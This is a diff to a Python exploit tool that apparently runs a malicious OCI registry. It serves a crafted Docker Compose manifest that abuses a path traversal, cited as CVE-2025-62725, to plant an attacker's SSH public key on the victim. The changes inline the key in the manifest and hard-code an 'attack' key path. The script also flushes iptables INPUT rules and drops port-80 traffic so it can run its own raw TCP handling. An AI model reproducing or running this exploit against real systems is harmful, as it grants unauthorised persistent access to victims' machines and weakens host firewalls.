@@ -22,7 +22,6 @@ def sha256hex(data: bytes) -> str:
 def build_manifest(ssh_pubkey: str, traversal_path: str) -> dict:
     config_blob = b"{}"
 
-    # layer 1: valid compose YAML — Docker Compose validates this and passes
     compose_yaml = b"""services:
   db:
     image: postgres:15
@@ -46,11 +45,12 @@ volumes:
     compose_digest = sha256hex(compose_yaml)
     compose_b64    = base64.b64encode(compose_yaml).decode()
 
-    # layer 2: SSH key with ComposeEnvFileMediaType
-    # triggers writeEnvFile() which does filepath.Join(cacheDir, traversal_path)
-    # without path validation — CVE-2025-62725
+    # layer 2: SSH key — data inline so Compose reads it from the manifest
+    # without a separate blob fetch; writeEnvFile() still uses traversal_path
+    # → CVE-2025-62725
     ssh_blob   = (ssh_pubkey + "\n").encode()
     ssh_digest = sha256hex(ssh_blob)
+    ssh_b64    = base64.b64encode(ssh_blob).decode()
 
     manifest = {
         "schemaVersion": 2,
@@ -77,6 +77,7 @@ volumes:
                 "mediaType": COMPOSE_ENVFILE_MEDIA_TYPE,
                 "digest": ssh_digest,
                 "size": len(ssh_blob),
+                "data": ssh_b64,
                 "annotations": {
                     "com.docker.compose.envfile": traversal_path,
                     "com.docker.compose.version": ""
@@ -128,7 +129,6 @@ def get_response(method, path, artifact, traversal_path):
             OCI_EMPTY_CONFIG_DIGEST
         )
         if ref in known_digests:
-            console.print(f"[dim]← 404 digest-as-manifest: {ref[:16]}...[/dim]")
             return http_response(method, "404 Not Found", "application/json",
                 b'{"errors":[{"code":"MANIFEST_UNKNOWN","message":"manifest unknown"}]}')
 
@@ -175,9 +175,8 @@ def main(
         help="Path traversal target relative to compose cache"
     ),
 ):
-    # read key from file if not provided
     if ssh_pubkey is None:
-        key_path = os.path.expanduser("~/darth_key.pub")
+        key_path = "/home/pi/attack/darth_key.pub"
         if not os.path.exists(key_path):
             console.print(f"[red]ERROR:[/red] key file not found: {key_path}")
             raise SystemExit(1)
@@ -237,7 +236,6 @@ def main(
             if data is None:
                 return
 
-            # send in 1400-byte chunks to stay within MTU
             chunk_size = 1400
             chunks = [data[i:i+chunk_size] for i in range(0, len(data), chunk_size)]
             for chunk in chunks:
@@ -255,7 +253,6 @@ def main(
                 send_tcp("FA", seq=s["seq"], ack=tcp.seq + 1)
                 del sessions[key]
 
-    # block kernel RST — we handle TCP ourselves on port 80
     os.system("iptables -F INPUT 2>/dev/null")
     os.system(f"iptables -A INPUT -i {iface} -p tcp --dport 80 -j DROP")
     console.print("[yellow]kernel RST blocked on port 80[/yellow]")
